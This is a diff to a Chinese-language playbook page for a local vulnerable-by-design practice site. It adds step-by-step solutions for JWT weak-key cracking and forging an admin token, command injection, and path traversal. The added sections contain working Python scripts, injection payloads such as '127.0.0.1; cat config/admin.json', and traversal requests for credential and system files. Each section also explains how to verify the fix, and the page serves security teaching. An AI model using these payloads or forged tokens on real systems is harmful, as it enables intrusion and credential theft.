@@ -30,9 +30,9 @@
     <div class="guide-head">
       <p class="admin-kicker">PLAYBOOK</p>
       <h1>题解与漏洞页面配置</h1>
-      <p>这里包含页面开关说明、SQL 注入与 XSS 的完整解题步骤，以及新增漏洞页面的方法。本页仅在 127.0.0.1 可访问。</p>
+      <p>这里包含页面开关说明、SQL 注入、XSS、JWT 越权、命令注入与任意文件读取的完整解题步骤，以及新增漏洞页面的方法。本页仅在 127.0.0.1 可访问。</p>
       <div class="guide-head-meta">
-        <span>SQLi</span><span>XSS</span><span>模块化</span><span>本地环境</span>
+        <span>SQLi</span><span>XSS</span><span>JWT</span><span>RCE</span><span>LFI</span>
       </div>
     </div>
 
@@ -40,8 +40,11 @@
       <a href="#switches">01 页面与开关</a>
       <a href="#sqli">02 SQL 注入题解</a>
       <a href="#xss">03 XSS 题解</a>
-      <a href="#extend">04 新建漏洞页面</a>
-      <a href="#faq">05 常见问题</a>
+      <a href="#jwt">04 JWT 越权题解</a>
+      <a href="#rce">05 命令注入题解</a>
+      <a href="#lfi">06 任意文件读取题解</a>
+      <a href="#extend">07 新建漏洞页面</a>
+      <a href="#faq">08 常见问题</a>
     </nav>
 
     <section class="admin-panel guide-section" id="switches">
@@ -64,7 +67,7 @@
       </div>
       <div class="guide-callout">
         <strong>当前默认状态</strong>
-        <span>新闻详情（SQLi）与站内搜索（XSS）均为页面在线、漏洞开启。</span>
+        <span>新闻详情（SQLi）、站内搜索（XSS）、设备连通性诊断（命令注入）、产品资料查阅（任意文件读取）均为页面在线、漏洞开启；平台鉴权默认为弱密钥模式。</span>
       </div>
     </section>
 
@@ -152,9 +155,198 @@
       <p>在控制台关闭「漏洞模式」后重新访问同一个 payload。页面仍正常显示搜索结果，但标签会被转义成文本，弹窗不再执行。</p>
     </section>
 
-    <section class="admin-panel guide-section" id="extend">
+    <section class="admin-panel guide-section" id="jwt">
       <div class="guide-section-head">
         <span>04</span>
+        <div>
+          <h2>JWT 弱密钥与越权</h2>
+          <p>入口：<code>/portal/login</code>，控制台与客户门户共用一套 JWT 鉴权</p>
+        </div>
+      </div>
+
+      <h3>第 1 步：用普通用户登录</h3>
+      <p>打开 <code>/portal</code>，使用任意一个演示账号登录。演示账号口令统一为 <code>Horizon@2026</code>，仅用于本地演练，与站点控制台的管理员密码无关。</p>
+      <div class="guide-table-wrap">
+        <table class="guide-table">
+          <thead><tr><th>账号</th><th>姓名</th><th>单位</th><th>角色</th></tr></thead>
+          <tbody>
+            <tr><td><code>zhangwei</code></td><td>张伟</td><td>华东风机制造 · 设备部</td><td>普通用户</td></tr>
+            <tr><td><code>liuyang</code></td><td>刘洋</td><td>精工机械 · 信息中心</td><td>普通用户</td></tr>
+            <tr><td><code>chenjing</code></td><td>陈静</td><td>蓝海新材 · 生产运营</td><td>普通用户</td></tr>
+            <tr><td><code>wangfang</code></td><td>王芳</td><td>恒信电子 · 工艺工程</td><td>普通用户</td></tr>
+            <tr><td><code>sunlei</code></td><td>孙磊</td><td>远大装备 · 设备管理</td><td>普通用户</td></tr>
+            <tr><td><code>admin</code></td><td>系统管理员</td><td>平台运营部</td><td>管理员</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <h3>第 2 步：取出 token 并解码</h3>
+      <p>登录成功后浏览器会写入 <code>hy_portal_token</code> Cookie。打开开发者工具 → Application → Cookies 复制它的值，或直接读取响应头中的 <code>Set-Cookie</code>。</p>
+      <p>JWT 由三段组成：<code>header.payload.signature</code>，前两段是 Base64URL 编码的 JSON，不需要密钥就能解码：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Python</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>import base64, json
+
+token = "粘贴浏览器里的 hy_portal_token"
+head, body, sign = token.split(".")
+decode = lambda s: base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+print(json.loads(decode(head)))
+print(json.loads(decode(body)))</code></pre>
+      </div>
+      <p>可以看到 <code>"role": "user"</code>、<code>"scope": "portal"</code>。弱密钥模式下，服务端完全信任这些声明。</p>
+
+      <h3>第 3 步：爆破签名密钥</h3>
+      <p>HS256 的密钥就是一个普通字符串。当前实现使用固定弱口令，用一个小字典即可命中：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Python</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>import base64, hashlib, hmac
+
+token = "粘贴浏览器里的 hy_portal_token"
+head, body, sign = token.split(".")
+decode = lambda s: base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+
+wordlist = ["secret", "123456", "password", "admin", "horizon",
+            "hongyuan", "horizon2026", "hy2026", "jwt", "changeme"]
+
+for key in wordlist:
+    mac = hmac.new(key.encode(), (head + "." + body).encode(), hashlib.sha256).digest()
+    if hmac.compare_digest(mac, decode(sign)):
+        print("命中密钥:", key)
+        break</code></pre>
+      </div>
+      <div class="guide-callout is-warn">
+        <strong>提示</strong>
+        <span>真实环境中密钥不在源码里，攻击者只能离线爆破。本靶场为了教学把密钥放在 <code>config/jwt.json</code>，可以直接对照验证；换成 rockyou 之类的字典，弱口令通常几秒内就会命中。</span>
+      </div>
+
+      <h3>第 4 步：改包提权</h3>
+      <p>拿到密钥后重新签发 token，把 <code>role</code> 改成 <code>admin</code>。签名只覆盖前两段，所以 payload 可以任意修改：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Python</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>import base64, hashlib, hmac, json
+
+token = "粘贴浏览器里的 hy_portal_token"
+key = "hy2026"
+head, body, sign = token.split(".")
+decode = lambda s: base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+encode = lambda b: base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+payload = json.loads(decode(body))
+payload["role"] = "admin"
+payload["name"] = "系统管理员"
+payload.pop("exp", None)
+
+new_body = encode(json.dumps(payload, separators=(",", ":")).encode())
+mac = hmac.new(key.encode(), (head + "." + new_body).encode(), hashlib.sha256).digest()
+print(head + "." + new_body + "." + encode(mac))</code></pre>
+      </div>
+      <p>把输出写回 <code>hy_portal_token</code> 后刷新页面：</p>
+      <ul class="guide-list">
+        <li><code>/portal</code> 右上角出现「运营后台」入口，<code>/portal/admin</code> 由 403 变为 200，可以看到全部客户、邮箱与工单，并能直接修改工单状态。</li>
+        <li>把同一个 token 放进 <code>hy_admin_token</code>，<code>/admin</code> 也能直接进入——弱密钥模式下不校验 <code>scope</code>。</li>
+      </ul>
+
+      <h3>第 5 步：验证修复</h3>
+      <p>在控制台「平台鉴权（JWT）」面板切换到安全模式，再使用同一个伪造 token：</p>
+      <ul class="guide-list">
+        <li>token 使用随机密钥签名，签名校验直接失败；</li>
+        <li>即使签名有效，<code>scope</code>、<code>iss</code>、<code>exp</code> 也会被校验；</li>
+        <li>角色以数据库为准，token 里的 <code>role</code> 声明被忽略。</li>
+      </ul>
+      <div class="guide-callout is-warn">
+        <strong>注意</strong>
+        <span>切换模式后旧 token 立即失效。如果用伪造凭证进入控制台，会掉回登录页；需要恢复默认弱密钥模式时，停止服务后删除 <code>data/auth.json</code>，或执行 <code>python tools/reset_auth_mode.py</code>。</span>
+      </div>
+
+      <h3>延伸思考</h3>
+      <ul class="guide-list">
+        <li>退出登录只是清除 Cookie，token 在有效期内仍然可用，这是无状态凭证的典型问题。</li>
+        <li>如果密钥足够强但校验不严，还可以尝试 <code>alg=none</code>、算法混淆、<code>kid</code> 注入等手法；本项目在安全模式下固定只接受 HS256。</li>
+      </ul>
+    </section>
+
+    <section class="admin-panel guide-section" id="rce">
+      <div class="guide-section-head">
+        <span>05</span>
+        <div>
+          <h2>命令注入题解</h2>
+          <p>入口：联系我们 → 自助服务 → 设备连通性诊断，路由 <code>/service/diagnose</code></p>
+        </div>
+      </div>
+
+      <h3>第 1 步：确认正常行为</h3>
+      <p>输入 <code>127.0.0.1</code>，页面返回 ping 统计信息与退出码 0：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>请求</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/service/diagnose?host=127.0.0.1</code></pre>
+      </div>
+
+      <h3>第 2 步：拼接命令</h3>
+      <p>漏洞模式下输入被直接拼进 <code>ping -n 2 -w 1000 &lt;host&gt;</code> 并由 shell 执行。Windows 用 <code>&amp;</code> 串联命令，Linux / macOS 用 <code>;</code>：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code># Windows
+/service/diagnose?host=127.0.0.1 &amp; whoami
+
+# Linux / macOS
+/service/diagnose?host=127.0.0.1; id</code></pre>
+      </div>
+      <p>诊断输出末尾会出现当前运行服务的系统账号，说明命令被执行。</p>
+
+      <h3>第 3 步：读取文件</h3>
+      <p>把 whoami 换成读取文件的命令，可以直接拿到管理员配置：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code># Windows
+/service/diagnose?host=127.0.0.1 &amp; type ..\config\admin.json
+
+# Linux / macOS
+/service/diagnose?host=127.0.0.1; cat config/admin.json</code></pre>
+      </div>
+      <div class="guide-callout is-warn">
+        <strong>URL 编码</strong>
+        <span>直接粘贴到地址栏时，空格与 <code>&amp;</code> 可能被浏览器改写，可以改用 <code>%20</code>（空格）与 <code>%26</code>（&amp;）：<code>/service/diagnose?host=127.0.0.1%20%26%20whoami</code>。</span>
+      </div>
+
+      <h3>第 4 步：验证修复</h3>
+      <p>在控制台关闭该模块的「漏洞模式」，再用同样的 payload：页面提示「目标格式不合法」，命令不会执行；正常 IP 仍然可以诊断。</p>
+      <p>对应代码：<code>modules/service_diagnose/handler.py</code>。安全实现先做正则白名单，再用参数数组调用 <code>subprocess.run</code>，不经过 shell。</p>
+    </section>
+
+    <section class="admin-panel guide-section" id="lfi">
+      <div class="guide-section-head">
+        <span>06</span>
+        <div>
+          <h2>任意文件读取题解</h2>
+          <p>入口：联系我们 → 自助服务 → 产品资料查阅，路由 <code>/resources/view</code></p>
+        </div>
+      </div>
+
+      <h3>第 1 步：确认参数</h3>
+      <p>页面右侧资料目录中的链接都形如 <code>?file=hy-edge-x5-brief.txt</code>，文件名直接出现在参数里：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>请求</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/resources/view?file=hy-edge-x5-brief.txt</code></pre>
+      </div>
+
+      <h3>第 2 步：路径穿越</h3>
+      <p>漏洞模式下文件名被直接拼接到 <code>downloads/</code> 目录，<code>../</code> 不会被拦截：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/resources/view?file=../config/admin.json
+/resources/view?file=../data/site.db
+/resources/view?file=../../../../Windows/win.ini</code></pre>
+      </div>
+      <p>第一个请求会直接返回管理员密码哈希，可以与 SQL 注入泄露的 <code>users</code> 表数据相互印证；读取 <code>site.db</code> 时会显示乱码，说明二进制文件同样可以被读取。</p>
+
+      <h3>第 3 步：验证修复</h3>
+      <p>关闭「漏洞模式」后，安全实现会拒绝包含 <code>/</code>、<code>\</code>、<code>..</code> 的文件名，解析路径后再次确认仍在 <code>downloads/</code> 内，并限制扩展名白名单。正常资料仍可查阅。</p>
+      <p>对应代码：<code>modules/resource_view/handler.py</code>。</p>
+    </section>
+
+    <section class="admin-panel guide-section" id="extend">
+      <div class="guide-section-head">
+        <span>07</span>
         <div>
           <h2>新建一个漏洞页面</h2>
           <p>复制模板即可，不需要修改主路由。</p>
@@ -202,10 +394,10 @@
 
     <section class="admin-panel guide-section" id="faq">
       <div class="guide-section-head">
-        <span>05</span>
+        <span>08</span>
         <div>
           <h2>常见问题</h2>
-          <p>启动、端口和状态重置。</p>
+          <p>启动、端口、鉴权模式与状态重置。</p>
         </div>
       </div>
 
@@ -226,6 +418,18 @@ python app.py --open</code></pre>
 
       <h3>恢复初始状态</h3>
       <p>停止服务后，删除 <code>data/site.db</code> 与 <code>data/modules.json</code>，再次启动即可重新生成初始数据，所有模块恢复为默认上线、漏洞开启。</p>
+
+      <h3>JWT 鉴权模式怎么恢复</h3>
+      <p>切换到安全模式后旧 token 全部失效，包括伪造的凭证。需要回到默认的弱密钥模式时，执行下面任一操作后重启服务：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>命令</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>python tools/reset_auth_mode.py
+# 或者直接删除状态文件
+del data\auth.json</code></pre>
+      </div>
+
+      <h3>门户账号登录失败</h3>
+      <p>演示账号口令统一为 <code>Horizon@2026</code>。连续 8 次失败会按 IP 锁定 10 分钟，重启服务即可清除；账号数据在 <code>members</code> 表中，重置 <code>data/site.db</code> 会重新写入。</p>
 
       <div class="guide-back"><a class="btn btn-dark" href="/admin">返回控制台 <span aria-hidden="true">→</span></a></div>
     </section>
